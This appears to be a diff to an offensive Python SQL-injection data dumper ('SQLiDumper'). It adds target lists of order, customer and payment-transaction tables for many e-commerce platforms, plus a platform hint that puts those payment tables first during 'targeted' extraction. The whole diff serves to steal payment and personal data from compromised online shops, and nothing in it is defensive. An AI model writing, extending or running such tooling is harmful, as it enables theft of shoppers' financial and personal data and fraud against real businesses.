@@ -173,6 +173,77 @@ class SQLiDumper:
             "cscart_orders", "cscart_userdata", "cscart_payment_processors",
             "cscart_profiles",
         ],
+        # ---- Drupal Commerce / Ubercart ----
+        "drupal_commerce": [
+            "commerce_order", "commerce_order__field_", "commerce_payment",
+            "commerce_payment_transaction", "commerce_customer_profile",
+            "commerce_order_item", "commerce_payment_method",
+            "commerce_product_variation__field_", "commerce_store",
+            # Ubercart (Drupal module)
+            "uc_orders", "uc_order_products", "uc_payment_receipts",
+            "uc_order_comments", "uc_customers",
+        ],
+        # ---- Zen Cart ----
+        "zencart": [
+            "zen_orders", "zen_customers", "zen_orders_total",
+            "zen_orders_products", "zen_address_book",
+            "zen_orders_status_history", "zen_customers_basket",
+            "zen_orders_products_attributes",
+            # Non-prefixed (common installs)
+            "orders", "customers", "orders_total", "address_book",
+        ],
+        # ---- nopCommerce (.NET — PascalCase tables) ----
+        "nopcommerce": [
+            # nopCommerce uses PascalCase; store lowered for matching
+            "order", "orderitem", "ordernote", "customer",
+            "customerrole", "shoppingcartitem", "recurringpayment",
+            "recurringpaymenthistory", "giftcard", "giftcardusagehistory",
+            "rewardpointshistory",
+        ],
+        # ---- X-Cart ----
+        "xcart": [
+            "xc_orders", "xc_profiles", "xc_order_items",
+            "xc_payment_transactions", "xc_addresses",
+            "xcart_orders", "xcart_customers", "xcart_payment",
+        ],
+        # ---- Saleor (Django / PostgreSQL) ----
+        "saleor": [
+            "order_order", "order_orderevent", "order_orderline",
+            "payment_payment", "payment_transaction",
+            "account_user", "account_address", "checkout_checkout",
+        ],
+        # ---- Medusa.js ----
+        "medusa": [
+            "order", "payment", "payment_session", "cart",
+            "customer", "line_item", "payment_collection",
+            "payment_provider",
+        ],
+        # ---- Bagisto (Laravel) ----
+        "bagisto": [
+            "orders", "order_items", "order_payment",
+            "customers", "addresses", "cart", "cart_items",
+            "order_comments", "invoices", "invoice_items",
+        ],
+        # ---- Ecwid / Lightspeed ----
+        "ecwid": [
+            "ecwid_orders", "ecwid_customers", "ecwid_products",
+            "ecwid_order_items",
+        ],
+        # ---- Shopware ----
+        "shopware": [
+            "s_order", "s_order_details", "s_user", "s_user_addresses",
+            "s_order_billingaddress", "s_order_shippingaddress",
+            "s_core_paymentmeans", "s_user_billingaddress",
+            # Shopware 6
+            "order", "order_transaction", "customer", "customer_address",
+            "payment_method", "order_line_item",
+        ],
+        # ---- Virtuemart (Joomla) ----
+        "virtuemart": [
+            "virtuemart_orders", "virtuemart_order_items",
+            "virtuemart_vmusers", "virtuemart_userinfos",
+            "virtuemart_order_histories", "virtuemart_paymentmethods",
+        ],
         # ---- Generic suffix-based matches (any prefix + these suffixes) ----
         "generic_order_payment": [
             "order_payments", "order_billing", "order_checkout",
@@ -2130,7 +2201,8 @@ class SQLiDumper:
         return results
 
     async def targeted_dump(self, sqli: SQLiResult,
-                            session: aiohttp.ClientSession) -> DumpedData:
+                            session: aiohttp.ClientSession,
+                            platform_hint: Optional[str] = None) -> DumpedData:
         """Perform targeted data extraction focusing on high-value tables.
         
         Pipeline:
@@ -2185,6 +2257,33 @@ class SQLiDumper:
             target_tables = prioritized[:10]  # Cap at 10 for general dumps
             logger.info(f"General dump: selected {len(target_tables)} tables: {target_tables}")
         else:
+            # v10: Platform hint — boost platform-specific tables to front
+            if platform_hint:
+                _platform_lower = platform_hint.lower().replace(" ", "")
+                _PLATFORM_CATEGORY_MAP = {
+                    "woocommerce": "woo_payments", "wordpress": "woo_payments",
+                    "magento": "magento_payments", "adobe_commerce": "magento_payments",
+                    "prestashop": "prestashop", "opencart": "opencart",
+                    "whmcs": "whmcs", "oscommerce": "oscommerce",
+                    "spree": "spree", "solidus": "spree",
+                    "cscart": "cscart", "cs-cart": "cscart",
+                    "drupal": "drupal_commerce", "ubercart": "drupal_commerce",
+                    "zencart": "zencart", "zen_cart": "zencart",
+                    "nopcommerce": "nopcommerce",
+                    "xcart": "xcart", "x-cart": "xcart",
+                    "saleor": "saleor", "medusa": "medusa",
+                    "bagisto": "bagisto", "shopware": "shopware",
+                    "virtuemart": "virtuemart", "ecwid": "ecwid",
+                }
+                _cat = _PLATFORM_CATEGORY_MAP.get(_platform_lower, "")
+                if _cat and _cat in self.TARGET_TABLES:
+                    _platform_names = set(self.TARGET_TABLES[_cat])
+                    target_tables.sort(key=lambda t: (
+                        0 if t.lower() in _platform_names or
+                        any(pn in t.lower() for pn in _platform_names if '_' in pn)
+                        else 1
+                    ))
+                    logger.info(f"[Platform] Boosted {_cat} tables for {platform_hint}")
             # Cap at 8 high-value tables to stay within timeout
             if len(target_tables) > 8:
                 logger.info(f"Found {len(target_tables)} high-value tables, capping at 8: {target_tables[:8]}")
